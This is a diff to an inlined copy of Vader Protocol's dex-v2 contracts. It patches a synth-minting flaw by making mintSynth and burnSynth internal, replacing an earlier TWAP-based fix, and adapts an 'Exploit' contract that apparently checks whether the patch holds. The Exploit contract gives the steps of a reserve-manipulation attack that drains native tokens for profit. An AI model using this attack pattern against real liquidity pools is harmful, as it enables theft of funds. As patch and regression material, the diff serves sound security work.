@@ -2,8 +2,8 @@
 pragma solidity =0.8.9;
 
 // ===========================================================================
-//  Inlined, UNMODIFIED audited Vader Protocol dex-v2 source (Code4rena 2021-11).
-//  The only change vs the on-repo source is that VaderMath's members are marked
+//  PATCHED copy: VaderPoolV2 has no external mintSynth/burnSynth (Vader 05634e2).
+//  Otherwise the only change vs the on-repo source: VaderMath's members are marked
 //  `internal` instead of `public` so the in-browser EVM can run the exploit
 //  without deploying+linking a separate library (the math is byte-identical).
 //  The registry Foundry test compiles the REAL public-library source unchanged.
@@ -176,19 +176,6 @@ interface IVaderPoolV2 is IBasePoolV2, IERC721 {
         uint256 price1CumulativeLast,
         uint32 blockTimestampLast
     );
-
-    function mintSynth(
-        IERC20 foreignAsset,
-        uint256 nativeDeposit,
-        address from,
-        address to
-    ) external returns (uint256 amountSynth);
-
-    function burnSynth(
-        IERC20 foreignAsset,
-        uint256 synthAmount,
-        address to
-    ) external returns (uint256 amountNative);
 
     function mintFungible(
         IERC20 foreignAsset,
@@ -1275,7 +1262,7 @@ contract BasePoolV2 is
         uint256 balanceForeign,
         uint112 reserveNative,
         uint112 reserveForeign
-    ) internal virtual {
+    ) internal {
         require(
             balanceNative <= type(uint112).max &&
                 balanceForeign <= type(uint112).max,
@@ -1378,17 +1365,6 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
     // Denotes whether the queue system is active
     bool public queueActive;
 
-    uint32 private constant _SYNTH_TWAP_PERIOD = 30 minutes;
-
-    struct SynthTwapObservation {
-        uint256 price0Cumulative;
-        uint256 price0Average;
-        uint32 timestamp;
-        bool initialized;
-    }
-
-    mapping(IERC20 => SynthTwapObservation) private synthTwapObservation;
-
     /* ========== CONSTRUCTOR ========== */
 
     /*
@@ -1462,69 +1438,7 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
         router = _router;
     }
 
-    function _update(
-        IERC20 foreignAsset,
-        uint256 balanceNative,
-        uint256 balanceForeign,
-        uint112 reserveNative,
-        uint112 reserveForeign
-    ) internal override {
-        super._update(
-            foreignAsset,
-            balanceNative,
-            balanceForeign,
-            reserveNative,
-            reserveForeign
-        );
-        if (balanceNative == 0 || balanceForeign == 0) return;
-        SynthTwapObservation storage obs = synthTwapObservation[foreignAsset];
-        uint32 ts = uint32(block.timestamp % 2**32);
-        (uint256 price0, , ) = cumulativePrices(foreignAsset);
-        if (!obs.initialized) {
-            obs.price0Cumulative = price0;
-            obs.timestamp = ts;
-            obs.initialized = true;
-            return;
-        }
-        unchecked {
-            uint32 elapsed = ts - obs.timestamp;
-            if (elapsed < _SYNTH_TWAP_PERIOD) return;
-            // Close the window: keep its average, then start the next one.
-            obs.price0Average = (price0 - obs.price0Cumulative) / elapsed;
-        }
-        obs.price0Cumulative = price0;
-        obs.timestamp = ts;
-    }
-
-    function _synthTwapReserves(
-        IERC20 foreignAsset
-    ) private view returns (uint256 reserveNative, uint256 reserveForeign) {
-        SynthTwapObservation storage obs = synthTwapObservation[foreignAsset];
-        (uint112 liveNative, uint112 liveForeign, uint32 lastTs) = getReserves(
-            foreignAsset
-        );
-        uint32 ts = uint32(block.timestamp % 2**32);
-        uint256 avgPrice0 = obs.price0Average;
-        unchecked {
-            uint32 elapsed = ts - obs.timestamp;
-            if (obs.initialized && elapsed >= _SYNTH_TWAP_PERIOD) {
-                // No update since the window matured: average the open window.
-                (uint256 price0, , ) = cumulativePrices(foreignAsset);
-                uint32 sinceLast = ts - lastTs;
-                if (sinceLast > 0 && liveNative != 0 && liveForeign != 0)
-                    price0 += ((uint256(liveForeign) << 112) / liveNative) * sinceLast;
-                avgPrice0 = (price0 - obs.price0Cumulative) / elapsed;
-            }
-        }
-        reserveNative = liveNative;
-        reserveForeign = (uint256(liveNative) * avgPrice0) >> 112;
-        require(
-            reserveNative != 0 && reserveForeign != 0,
-            "VaderPoolV2: Synth TWAP not ready"
-        );
-    }
-
-    /*
+    /* FIX: internal, no external caller can mint synths (Vader removed synths, 05634e2).
      * @dev Allows minting of synthetic assets corresponding to the {foreignAsset} based
      * on the native asset amount deposited and returns the minted synth asset amount.
      *
@@ -1541,8 +1455,7 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
         address from,
         address to
     )
-        external
-        override
+        internal
         nonReentrant
         supportedToken(foreignAsset)
         returns (uint256 amountSynth)
@@ -1556,13 +1469,9 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
                 IERC20Extended(address(foreignAsset))
             );
 
-        (uint112 liveNative, uint112 liveForeign, ) = getReserves(
+        (uint112 reserveNative, uint112 reserveForeign, ) = getReserves(
             foreignAsset
         ); // gas savings
-
-        (uint256 reserveNative, uint256 reserveForeign) = _synthTwapReserves(
-            foreignAsset
-        );
 
         amountSynth = VaderMath.calculateSwap(
             nativeDeposit,
@@ -1573,16 +1482,16 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
         // TODO: Clarify
         _update(
             foreignAsset,
-            liveNative + nativeDeposit,
-            liveForeign,
-            liveNative,
-            liveForeign
+            reserveNative + nativeDeposit,
+            reserveForeign,
+            reserveNative,
+            reserveForeign
         );
 
         synth.mint(to, amountSynth);
     }
 
-    /*
+    /* FIX: internal, no external caller can redeem synths (Vader removed synths, 05634e2).
      * @dev Allows burning of synthetic assets corresponding to the {foreignAsset}
      * and returns the redeemed amount of native asset.
      *
@@ -1596,7 +1505,7 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
         IERC20 foreignAsset,
         uint256 synthAmount,
         address to
-    ) external override nonReentrant returns (uint256 amountNative) {
+    ) internal nonReentrant returns (uint256 amountNative) {
         ISynth synth = synthFactory.synths(foreignAsset);
 
         require(
@@ -1612,13 +1521,9 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
         IERC20(synth).safeTransferFrom(msg.sender, address(this), synthAmount);
         synth.burn(synthAmount);
 
-        (uint112 liveNative, uint112 liveForeign, ) = getReserves(
+        (uint112 reserveNative, uint112 reserveForeign, ) = getReserves(
             foreignAsset
         ); // gas savings
-
-        (uint256 reserveNative, uint256 reserveForeign) = _synthTwapReserves(
-            foreignAsset
-        );
 
         amountNative = VaderMath.calculateSwap(
             synthAmount,
@@ -1629,10 +1534,10 @@ contract VaderPoolV2 is IVaderPoolV2, BasePoolV2, Ownable {
         // TODO: Clarify
         _update(
             foreignAsset,
-            liveNative - amountNative,
-            liveForeign,
-            liveNative,
-            liveForeign
+            reserveNative - amountNative,
+            reserveForeign,
+            reserveNative,
+            reserveForeign
         );
 
         nativeAsset.safeTransfer(to, amountNative);
@@ -2256,7 +2161,7 @@ contract Exploit {
         // 1. Lopsided liquidity spikes reserveForeign (native looks valuable to mint against).
         uint256 attackerLP = pool.mintFungible(IERC20(address(foreignAsset)), 1 ether, fBig, address(this), address(this));
         // 2. Mint synths cheaply against the manipulated spot reserves.
-        uint256 minted = pool.mintSynth(IERC20(address(foreignAsset)), d, address(this), address(this));
+        uint256 minted = IVaderPoolV2Synths(address(pool)).mintSynth(IERC20(address(foreignAsset)), d, address(this), address(this));
         Synth synth = Synth(address(factory.synths(IERC20(address(foreignAsset)))));
         // 3. Unwind the liquidity, crashing reserveForeign back down (native now "cheap").
         IERC20Extended lpTok = wrapper.tokens(IERC20(address(foreignAsset)));
@@ -2264,7 +2169,7 @@ contract Exploit {
         pool.burnFungible(IERC20(address(foreignAsset)), attackerLP, address(this));
         // 4. Redeem the synths at the manipulated (low) redemption price for lots of native.
         IERC20(address(synth)).approve(address(pool), type(uint256).max);
-        pool.burnSynth(IERC20(address(foreignAsset)), minted, address(this));
+        IVaderPoolV2Synths(address(pool)).burnSynth(IERC20(address(foreignAsset)), minted, address(this));
 
         // 5. Rebalance through the REAL router so the attack nets a profit in BOTH assets.
         IERC20[] memory path = new IERC20[](2);
@@ -2287,4 +2192,10 @@ contract Exploit {
         require(netNative > 90 ether, "no native profit");
         require(netForeign >= 0, "foreign not recovered");
     }
+}
+
+// The pre-fix synth entry points: the exploit sends the same calldata as before.
+interface IVaderPoolV2Synths {
+    function mintSynth(IERC20 foreignAsset, uint256 nativeDeposit, address from, address to) external returns (uint256 amountSynth);
+    function burnSynth(IERC20 foreignAsset, uint256 synthAmount, address to) external returns (uint256 amountNative);
 }
